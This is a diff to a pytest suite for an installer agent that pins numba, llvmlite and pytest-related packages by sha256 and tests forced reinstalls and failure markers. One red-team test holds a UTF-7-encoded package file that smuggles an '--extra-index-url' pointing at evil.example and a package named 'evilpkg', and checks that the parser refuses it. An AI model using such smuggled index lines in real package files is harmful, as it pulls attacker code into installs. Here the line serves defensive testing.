@@ -96,10 +96,11 @@ def test_the_committed_file_pins_the_kernels_versions_with_their_digests():
     from extended import topstep_kernel as KN
     text = MW.PACKAGES_FILE.read_text(encoding="utf-8")
     pins = AG.parse_packages(text)
-    assert {n: v for n, (v, _) in pins.items()} == {"numba": KN.NUMBA_VERSION, "llvmlite": KN.LLVMLITE_VERSION}
+    kernel = {n: pins[n] for n in ("numba", "llvmlite")}                   # Q-278: the parity packages are beside them
+    assert {n: v for n, (v, _) in kernel.items()} == {"numba": KN.NUMBA_VERSION, "llvmlite": KN.LLVMLITE_VERSION}
     assert all(len(h) >= 1 and all(re.fullmatch(r"[0-9a-f]{64}", x) for x in h) for _, h in pins.values())
     fast = tomllib.loads((ROOT / "pyproject.toml").read_text(encoding="utf-8"))["project"]["optional-dependencies"]["fast"]
-    assert sorted(fast) == sorted(f"{n}=={v}" for n, (v, _) in pins.items())
+    assert sorted(fast) == sorted(f"{n}=={v}" for n, (v, _) in kernel.items())
     for url in ("https://pypi.org/pypi/numba/0.68.1/json", "https://pypi.org/pypi/llvmlite/0.50.0/json"):
         assert url in text                                         # the source of every digest, cited
     assert re.search(r"read with curl from the JSON API on \d{4}-\d{2}-\d{2}", text)
@@ -107,6 +108,59 @@ def test_the_committed_file_pins_the_kernels_versions_with_their_digests():
         assert wheel in text
     assert "ASSUMED to be arm64" in text and "platform.machine()" in text      # m-4: an assumption, said so
     assert AG.parse_packages(MW.PACKAGES_FILE.read_bytes()) == pins             # plain ASCII, as bytes too
+
+
+PARITY_PINS = {"pytest": "9.1.1", "pluggy": "1.6.0", "iniconfig": "2.3.0", "packaging": "26.3", "pygments": "2.21.0",
+               "pytest-xdist": "3.6.1", "execnet": "2.1.2"}
+
+
+def test_the_file_still_parses_under_the_agents_rules_and_pins_the_parity_packages(tmp_path):
+    """Q-278: the whole file parses (plain ASCII, name==version with sha256 digests, nothing else) and carries the
+    parity check's pytest and pytest-xdist with every runtime dependency, each one hash, a pure-Python wheel, its
+    PyPI JSON source cited -- and the agent's rendering of the pins (what pip is given) holds every one."""
+    data = MW.PACKAGES_FILE.read_bytes()
+    pins = AG.parse_packages(data)
+    assert {n: pins[n][0] for n in PARITY_PINS} == PARITY_PINS
+    assert all(len(pins[n][1]) == 1 for n in PARITY_PINS)
+    text = data.decode("ascii")
+    for n, v in PARITY_PINS.items():
+        assert f"https://pypi.org/pypi/{n}/{v}/json" in text, n
+        assert f"{n.replace('-', '_')}-{v}-py3-none-any.whl" in text, n
+    rendered = AG.render_pins(pins).decode("ascii")
+    assert all(f"{n}=={v} --hash=sha256:{pins[n][1][0]}" in rendered for n, v in PARITY_PINS.items())
+    assert "--index-url" not in rendered and "http" not in rendered
+    for bad, why in ((data + b"pytest==9.1.1 --hash=sha256:" + b"0" * 64 + b"\n", "pinned twice"),
+                     (data + b"zzz==1.0\n", "not `name==version")):       # the positive controls: the parse can refuse
+        with pytest.raises(AG.PackageFileError, match=why):
+            AG.parse_packages(bad)
+
+
+def test_the_pins_cover_the_parity_packages_runtime_dependencies_for_the_mac():
+    """The agent installs with --no-deps: every dependency pytest and pytest-xdist declare for darwin and Python 3.12
+    (extras and the win32 and old-Python markers aside) must be a pin of its own, at a version that satisfies it, and
+    at the version this machine has installed."""
+    import importlib.metadata as md
+    from packaging.markers import Marker
+    from packaging.requirements import Requirement
+    pins = AG.parse_packages(MW.PACKAGES_FILE.read_bytes())
+    env = {"sys_platform": "darwin", "platform_system": "Darwin", "python_version": "3.12", "extra": "",
+           "python_full_version": "3.12.0", "os_name": "posix", "platform_machine": "arm64"}
+    todo, seen = ["pytest", "pytest-xdist"], set()
+    while todo:
+        name = AG.canonical(todo.pop())
+        if name in seen:
+            continue
+        seen.add(name)
+        assert name in pins, f"{name} is needed on the Mac and not pinned"
+        assert pins[name][0] == md.version(name), f"{name}: pinned {pins[name][0]}, installed {md.version(name)}"
+        for r in md.requires(name) or []:
+            req = Requirement(r)
+            if req.marker is not None and not req.marker.evaluate(env):
+                continue
+            assert req.specifier.contains(pins[AG.canonical(req.name)][0], prereleases=True), r
+            todo.append(req.name)
+    assert {"pytest", "pytest-xdist", "execnet", "pluggy", "iniconfig", "packaging", "pygments"} <= seen
+    assert Marker('sys_platform == "win32"').evaluate(env) is False        # the control: colorama is rightly absent
 
 
 def test_the_operator_setup_names_the_file_as_the_agents_own():
@@ -173,7 +227,7 @@ def test_the_red_teams_utf7_file_is_refused_before_pip(world):
     body = UTF7 + MW.PACKAGES_FILE.read_text(encoding="utf-8")
     options, reqs = MW.pip_read(body.encode("ascii"))               # the attack is real in pip's reading
     assert options == ["--extra-index-url https://evil.example/simple"]
-    assert {n for n, _, _ in reqs} == {"evilpkg", "numba", "llvmlite"}
+    assert {n for n, _, _ in reqs} == {"evilpkg", *MW.file_pins()}
     with pytest.raises(AG.PackageFileError, match="coding"):
         AG.parse_packages(body.encode("ascii"))
     set_file(world, body)
@@ -235,7 +289,7 @@ def test_missing_packages_are_installed_once_with_the_exact_command_then_the_run
     assert sorted(fp.added) == sorted(MW.file_pins())                # nothing outside the file (--no-deps)
     assert fp.installed["numpy"] == "2.5.2"
     m = marker(world)
-    assert m["state"] == "installed" and m["pip_exit"] == 0 and m["short_after"] == [] and len(m["short"]) == 2
+    assert m["state"] == "installed" and m["pip_exit"] == 0 and m["short_after"] == [] and len(m["short"]) == len(MW.file_pins())
     assert m["forced"] == [] and m["pip_file_sha256"] == hashlib.sha256(data).hexdigest()
     assert m["machine"] == platform.machine() and world.status()["packages"]["machine"] == platform.machine()
     assert world.status()["packages"]["state"] == "installed"
@@ -246,7 +300,7 @@ def test_missing_packages_are_installed_once_with_the_exact_command_then_the_run
 def test_a_version_that_differs_is_replaced_and_no_other_package_touched(world):
     world.assign([])
     others = {"numpy": "2.5.2", "pandas": "3.0.5", "scipy": "1.18.1"}
-    fp = MW.FakePip({"numba": "0.60.0", "llvmlite": MW.file_pins()["llvmlite"], **others})
+    fp = MW.FakePip({**{k: v for k, v in MW.file_pins().items() if k != "numba"}, "numba": "0.60.0", **others})
     a, said = agent(world, fp)
     assert a.wake() == AG.OK, said
     assert len(fp.calls) == 1 and fp.installed["numba"] == MW.file_pins()["numba"]
@@ -391,7 +445,7 @@ def test_after_a_failed_install_the_next_try_is_forced_for_its_pins(world):
     install can leave) is redone at the next wake with --force-reinstall for the pins it was for, whatever version
     reads; once installed, a later wake calls no pip."""
     world.assign([])
-    fp = MW.FakePip({"llvmlite": MW.file_pins()["llvmlite"]}, mode="mismatch")
+    fp = MW.FakePip({k: v for k, v in MW.file_pins().items() if k != "numba"}, mode="mismatch")
     a, said = agent(world, fp)
     a.wake()
     assert marker(world)["state"] == "failed" and marker(world)["short_names"] == ["numba"]
@@ -512,14 +566,14 @@ def test_an_install_stopped_inside_pip_leaves_its_own_mark_and_the_next_wake_for
     with pytest.raises(KeyboardInterrupt):
         a.wake()
     assert seen == ["installing"] and marker(world)["state"] == "installing"
-    assert marker(world)["short_names"] == ["llvmlite", "numba"] and not RL.LOCK.exists()
+    assert marker(world)["short_names"] == sorted(MW.file_pins()) and not RL.LOCK.exists()
     assert fp.installed == MW.file_pins()                            # installed before the stop: versions read right
     fp2 = MW.FakePip(dict(fp.installed))
     a2, said2 = agent(world, fp2)
     assert a2.wake() == AG.OK, said2
     assert len(fp2.calls) == 1 and "--force-reinstall" in fp2.calls[0][0]
     assert fp2.calls[0][2] == MW.rendered() and marker(world)["state"] == "installed"
-    assert marker(world)["forced"] == ["llvmlite", "numba"]
+    assert marker(world)["forced"] == sorted(MW.file_pins())
 
 
 def test_each_wake_starts_without_the_last_wakes_outcome(world, monkeypatch):
